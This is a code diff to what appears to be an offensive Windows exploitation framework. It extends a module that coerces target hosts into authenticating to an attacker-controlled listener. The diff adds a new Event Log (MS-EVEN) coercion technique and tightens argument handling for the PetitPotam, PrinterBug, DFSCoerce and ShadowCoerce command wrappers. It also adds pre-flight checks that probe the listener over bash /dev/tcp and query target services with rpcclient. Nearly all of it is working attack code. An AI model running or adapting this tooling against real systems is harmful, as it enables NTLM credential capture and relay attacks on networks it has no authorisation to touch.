@@ -58,6 +58,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 logger = logging.getLogger(__name__)
 
@@ -70,6 +71,28 @@ _EFSR_UUID = "c681d488-d850-11d0-8c52-00c04fd90f7e"   # MS-EFSR
 _RPRN_UUID = "12345678-1234-abcd-ef00-0123456789ab"   # MS-RPRN
 _DFSNM_UUID = "4fc742e0-4a10-11cf-8273-00aa004ae673"  # MS-DFSNM
 _FSRVP_UUID = "a8e0653c-2744-4389-a61d-7373df8b2292"  # MS-FSRVP
+
+# RPC interface UUID for MS-EVEN
+_EVEN_UUID = "82273fdc-e32a-18c3-3f78-827929dc23ea"  # MS-EVEN (Eventlog)
+
+# Patch KB mappings for OS-version-aware detection
+_PATCH_KB: dict[str, dict[str, Any]] = {
+    "CVE-2021-36942": {
+        "description": "PetitPotam unauthenticated variant",
+        "date": "2021-08",
+        "kbs": ["KB5005565", "KB5005566", "KB5005568", "KB5005613"],
+    },
+    "CVE-2022-26925": {
+        "description": "PetitPotam authenticated variant hardened",
+        "date": "2022-05",
+        "kbs": ["KB5013941", "KB5013942", "KB5013943", "KB5013944"],
+    },
+    "DFSCoerce": {
+        "description": "DFS coercion patched",
+        "date": "2022-06",
+        "kbs": ["KB5014692", "KB5014697", "KB5014699", "KB5014702"],
+    },
+}
 
 # Technique metadata
 _TECHNIQUES: dict[str, dict[str, Any]] = {
@@ -84,6 +107,8 @@ _TECHNIQUES: dict[str, dict[str, Any]] = {
         "description": "EFS Remote Protocol coercion via EfsRpcOpenFileRaw",
         "patched": True,
         "unauthenticated": True,
+        "required_service": "EFS",
+        "patch_kbs": _PATCH_KB.get("CVE-2021-36942", {}).get("kbs", []),
     },
     "printerbug": {
         "name": "PrinterBug (MS-RPRN)",
@@ -96,6 +121,8 @@ _TECHNIQUES: dict[str, dict[str, Any]] = {
         "description": "Print Spooler notification coercion",
         "patched": False,
         "unauthenticated": False,
+        "required_service": "Spooler",
+        "patch_kbs": [],
     },
     "dfscoerce": {
         "name": "DFSCoerce (MS-DFSNM)",
@@ -108,6 +135,8 @@ _TECHNIQUES: dict[str, dict[str, Any]] = {
         "description": "DFS Namespace Management Protocol coercion",
         "patched": False,
         "unauthenticated": False,
+        "required_service": "DFS",
+        "patch_kbs": _PATCH_KB.get("DFSCoerce", {}).get("kbs", []),
     },
     "shadowcoerce": {
         "name": "ShadowCoerce (MS-FSRVP)",
@@ -120,6 +149,22 @@ _TECHNIQUES: dict[str, dict[str, Any]] = {
         "description": "File Server VSS Agent coercion",
         "patched": False,
         "unauthenticated": False,
+        "required_service": "FSRVP",
+        "patch_kbs": [],
+    },
+    "cheeseounce": {
+        "name": "CheeseOunce (MS-EVEN)",
+        "interface": _EVEN_UUID,
+        "pipe": r"\pipe\eventlog",
+        "alt_pipes": [],
+        "function": "ElfrOpenBELW / ElfrRegisterEventSourceW",
+        "port": 445,
+        "cve": None,
+        "description": "Event Log service coercion via MS-EVEN",
+        "patched": False,
+        "unauthenticated": False,
+        "required_service": "EventLog",
+        "patch_kbs": [],
     },
 }
 
@@ -203,7 +248,7 @@ class CoercionModule(BaseModule):
             option_type=OptionType.ENUM,
             required=True,
             default="petitpotam",
-            choices=["petitpotam", "printerbug", "dfscoerce", "shadowcoerce", "all"],
+            choices=["petitpotam", "printerbug", "dfscoerce", "shadowcoerce", "cheeseounce", "all"],
         )
         self.register_option(
             name="DOMAIN",
@@ -317,6 +362,18 @@ class CoercionModule(BaseModule):
             f"on {listener}:{listener_port}"
         )
         output_lines.append("")
+
+        # Pre-flight: check listener reachability
+        listener_ok = await self._check_listener_reachable(
+            session, listener, listener_port,
+        )
+        if not listener_ok:
+            output_lines.append(
+                f"[!] WARNING: Listener at {listener}:{listener_port} "
+                f"does not appear to be reachable. Coercion will proceed "
+                f"but captured authentication may be lost."
+            )
+            output_lines.append("")
 
         try:
             techniques_to_run = (
@@ -527,12 +584,15 @@ class CoercionModule(BaseModule):
         pipe: str,
     ) -> dict[str, Any]:
         """Execute a coercion technique through a specific named pipe."""
-        listener_unc = f"\\\\{listener}\\{uuid.uuid4().hex[:8]}"
+        # Build UNC path correctly from components -- do NOT strip
+        # backslashes with .replace()
+        share_name = uuid.uuid4().hex[:8]
+        listener_unc = f"\\\\{listener}\\{share_name}"
 
         if technique == "petitpotam":
             return await self._coerce_petitpotam(
-                session, rhost, listener_unc, domain, username, password,
-                ntlm_hash, pipe,
+                session, rhost, listener_unc, listener, domain, username,
+                password, ntlm_hash, pipe,
             )
         elif technique == "printerbug":
             return await self._coerce_printerbug(
@@ -541,13 +601,18 @@ class CoercionModule(BaseModule):
             )
         elif technique == "dfscoerce":
             return await self._coerce_dfscoerce(
-                session, rhost, listener_unc, domain, username, password,
-                ntlm_hash,
+                session, rhost, listener_unc, listener, domain, username,
+                password, ntlm_hash,
             )
         elif technique == "shadowcoerce":
             return await self._coerce_shadowcoerce(
-                session, rhost, listener_unc, domain, username, password,
-                ntlm_hash,
+                session, rhost, listener_unc, listener, domain, username,
+                password, ntlm_hash,
+            )
+        elif technique == "cheeseounce":
+            return await self._coerce_cheeseounce(
+                session, rhost, listener_unc, listener, domain, username,
+                password, ntlm_hash,
             )
         else:
             return {
@@ -561,6 +626,7 @@ class CoercionModule(BaseModule):
         session: Any,
         rhost: str,
         listener_unc: str,
+        listener_ip: str,
         domain: str | None,
         username: str | None,
         password: str | None,
@@ -568,21 +634,30 @@ class CoercionModule(BaseModule):
         pipe: str,
     ) -> dict[str, Any]:
         """Execute PetitPotam (MS-EFSR) coercion."""
+        safe_rhost = sanitize_command_arg(rhost)
+        safe_listener = sanitize_command_arg(listener_ip)
+
         auth_parts: list[str] = []
         if domain and username:
-            auth = f"{domain}/{username}"
+            safe_domain = sanitize_command_arg(domain)
+            safe_username = sanitize_command_arg(username)
+            auth = f"{safe_domain}/{safe_username}"
             if password:
-                auth += f":{password}"
+                safe_password = sanitize_command_arg(password)
+                auth += f":{safe_password}"
             auth_parts.append(auth)
         else:
             auth_parts.append("''")
 
         cmd_parts = ["petitpotam.py"]
         if ntlm_hash:
-            cmd_parts.append(f"-hashes {self._normalize_ntlm_hash(ntlm_hash)}")
+            safe_hash = sanitize_command_arg(ntlm_hash)
+            cmd_parts.append(f"-hashes {self._normalize_ntlm_hash(safe_hash)}")
         if pipe != _TECHNIQUES["petitpotam"]["pipe"]:
             cmd_parts.append(f"-pipe {pipe}")
-        cmd_parts.extend([listener_unc.replace("\\\\", ""), rhost])
+        # Build the listener argument correctly -- petitpotam.py expects
+        # the listener IP/hostname, NOT a mangled UNC path
+        cmd_parts.extend([safe_listener, safe_rhost])
         if auth_parts:
             cmd_parts.insert(1, auth_parts[0])
 
@@ -622,13 +697,20 @@ class CoercionModule(BaseModule):
                 "error": "PrinterBug requires authenticated access (set DOMAIN/USERNAME)",
             }
 
-        auth = f"{domain}/{username}"
-        if password:
-            auth += f":{password}"
+        safe_domain = sanitize_command_arg(domain)
+        safe_username = sanitize_command_arg(username)
+        safe_rhost = sanitize_command_arg(rhost)
+        safe_listener = sanitize_command_arg(listener)
 
-        cmd_parts = ["printerbug.py", auth, f"{rhost}", f"{listener}"]
+        auth = f"{safe_domain}/{safe_username}"
+        if password:
+            safe_password = sanitize_command_arg(password)
+            auth += f":{safe_password}"
+
+        cmd_parts = ["printerbug.py", auth, safe_rhost, safe_listener]
         if ntlm_hash:
-            cmd_parts.append(f"-hashes {self._normalize_ntlm_hash(ntlm_hash)}")
+            safe_hash = sanitize_command_arg(ntlm_hash)
+            cmd_parts.append(f"-hashes {self._normalize_ntlm_hash(safe_hash)}")
 
         cmd = " ".join(cmd_parts)
         stdout, stderr, rc = await self._exec(session, cmd)
@@ -651,6 +733,7 @@ class CoercionModule(BaseModule):
         session: Any,
         rhost: str,
         listener_unc: str,
+        listener_ip: str,
         domain: str | None,
         username: str | None,
         password: str | None,
@@ -664,20 +747,25 @@ class CoercionModule(BaseModule):
                 "error": "DFSCoerce requires authenticated access (set DOMAIN/USERNAME)",
             }
 
-        auth = f"{domain}/{username}"
-        if password:
-            auth += f":{password}"
+        safe_domain = sanitize_command_arg(domain)
+        safe_username = sanitize_command_arg(username)
+        safe_rhost = sanitize_command_arg(rhost)
+        safe_listener = sanitize_command_arg(listener_ip)
 
         cmd_parts = [
             "dfscoerce.py",
-            "-d", domain,
-            "-u", username,
+            "-d", safe_domain,
+            "-u", safe_username,
         ]
         if password:
-            cmd_parts.extend(["-p", password])
+            safe_password = sanitize_command_arg(password)
+            cmd_parts.extend(["-p", safe_password])
         if ntlm_hash:
-            cmd_parts.extend(["-hashes", self._normalize_ntlm_hash(ntlm_hash)])
-        cmd_parts.extend([listener_unc.replace("\\\\", ""), rhost])
+            safe_hash = sanitize_command_arg(ntlm_hash)
+            cmd_parts.extend(["-hashes", self._normalize_ntlm_hash(safe_hash)])
+        # Pass listener IP directly -- tools expect the IP, not a
+        # broken UNC path
+        cmd_parts.extend([safe_listener, safe_rhost])
 
         cmd = " ".join(cmd_parts)
         stdout, stderr, rc = await self._exec(session, cmd)
@@ -700,6 +788,7 @@ class CoercionModule(BaseModule):
         session: Any,
         rhost: str,
         listener_unc: str,
+        listener_ip: str,
         domain: str | None,
         username: str | None,
         password: str | None,
@@ -713,20 +802,25 @@ class CoercionModule(BaseModule):
                 "error": "ShadowCoerce requires authenticated access (set DOMAIN/USERNAME)",
             }
 
-        auth = f"{domain}/{username}"
-        if password:
-            auth += f":{password}"
+        safe_domain = sanitize_command_arg(domain)
+        safe_username = sanitize_command_arg(username)
+        safe_rhost = sanitize_command_arg(rhost)
+        safe_listener = sanitize_command_arg(listener_ip)
 
         cmd_parts = [
             "shadowcoerce.py",
-            "-d", domain,
-            "-u", username,
+            "-d", safe_domain,
+            "-u", safe_username,
         ]
         if password:
-            cmd_parts.extend(["-p", password])
+            safe_password = sanitize_command_arg(password)
+            cmd_parts.extend(["-p", safe_password])
         if ntlm_hash:
-            cmd_parts.extend(["-hashes", self._normalize_ntlm_hash(ntlm_hash)])
-        cmd_parts.extend([listener_unc.replace("\\\\", ""), rhost])
+            safe_hash = sanitize_command_arg(ntlm_hash)
+            cmd_parts.extend(["-hashes", self._normalize_ntlm_hash(safe_hash)])
+        # Pass listener IP directly -- tools expect the IP, not a broken
+        # UNC path
+        cmd_parts.extend([safe_listener, safe_rhost])
 
         cmd = " ".join(cmd_parts)
         stdout, stderr, rc = await self._exec(session, cmd)
@@ -743,6 +837,129 @@ class CoercionModule(BaseModule):
             "output": stdout,
             "error": stderr if not success else "",
         }
+
+    async def _coerce_cheeseounce(
+        self,
+        session: Any,
+        rhost: str,
+        listener_unc: str,
+        listener_ip: str,
+        domain: str | None,
+        username: str | None,
+        password: str | None,
+        ntlm_hash: str | None,
+    ) -> dict[str, Any]:
+        """Execute CheeseOunce (MS-EVEN) coercion.
+
+        Abuses the Event Log Remoting Protocol (MS-EVEN) to force
+        authentication to an attacker-controlled listener.
+        """
+        if not domain or not username:
+            return {
+                "success": False,
+                "technique": "cheeseounce",
+                "error": "CheeseOunce requires authenticated access (set DOMAIN/USERNAME)",
+            }
+
+        safe_domain = sanitize_command_arg(domain)
+        safe_username = sanitize_command_arg(username)
+        safe_rhost = sanitize_command_arg(rhost)
+        safe_listener = sanitize_command_arg(listener_ip)
+
+        # CheeseOunce uses rpcclient-style or custom Impacket script
+        cmd_parts = [
+            "cheeseounce.py",
+            "-d", safe_domain,
+            "-u", safe_username,
+        ]
+        if password:
+            safe_password = sanitize_command_arg(password)
+            cmd_parts.extend(["-p", safe_password])
+        if ntlm_hash:
+            safe_hash = sanitize_command_arg(ntlm_hash)
+            cmd_parts.extend(["-hashes", self._normalize_ntlm_hash(safe_hash)])
+        cmd_parts.extend([safe_listener, safe_rhost])
+
+        cmd = " ".join(cmd_parts)
+        stdout, stderr, rc = await self._exec(session, cmd)
+
+        success = (
+            rc == 0
+            or "triggered" in stdout.lower()
+            or "success" in stdout.lower()
+        )
+
+        return {
+            "success": success,
+            "technique": "cheeseounce",
+            "output": stdout,
+            "error": stderr if not success else "",
+        }
+
+    # ======================================================================
+    # Internal helpers -- pre-flight checks
+    # ======================================================================
+
+    async def _check_listener_reachable(
+        self, session: Any, listener: str, listener_port: int,
+    ) -> bool:
+        """Verify that the listener is reachable from the attacker host.
+
+        Performs a quick TCP connect check to ensure the relay/capture
+        tool is actually running before triggering coercion.
+        """
+        try:
+            # Use bash to check if the port is open on the listener
+            stdout, _, rc = await self._exec(
+                session,
+                f"bash -c 'echo > /dev/tcp/{sanitize_command_arg(listener)}/{int(listener_port)}' 2>/dev/null",
+            )
+            return rc == 0
+        except Exception:
+            return False
+
+    async def _check_service_running(
+        self, session: Any, rhost: str, service_name: str,
+        domain: str | None, username: str | None,
+        password: str | None, ntlm_hash: str | None,
+    ) -> bool | None:
+        """Check if a Windows service is running on the target.
+
+        Returns ``True`` if running, ``False`` if stopped, ``None`` if
+        the check could not be performed.
+        """
+        safe_rhost = sanitize_command_arg(rhost)
+        safe_service = sanitize_command_arg(service_name)
+
+        auth_parts: list[str] = []
+        if domain and username:
+            safe_domain = sanitize_command_arg(domain)
+            safe_username = sanitize_command_arg(username)
+            auth = f"{safe_domain}/{safe_username}"
+            if password:
+                auth += f":{sanitize_command_arg(password)}"
+            auth_parts.append(auth)
+
+        # Use rpcclient or smbclient to query the service
+        if auth_parts:
+            cmd = (
+                f"rpcclient -U {auth_parts[0]} //{safe_rhost} "
+                f"-c 'queryservice {safe_service}' 2>/dev/null"
+            )
+        else:
+            cmd = (
+                f"rpcclient -U '' -N //{safe_rhost} "
+                f"-c 'queryservice {safe_service}' 2>/dev/null"
+            )
+        try:
+            stdout, _, rc = await self._exec(session, cmd)
+            if "running" in stdout.lower():
+                return True
+            if "stopped" in stdout.lower():
+                return False
+        except Exception:
+            pass
+        return None
 
     # ======================================================================
     # Internal helpers -- utility
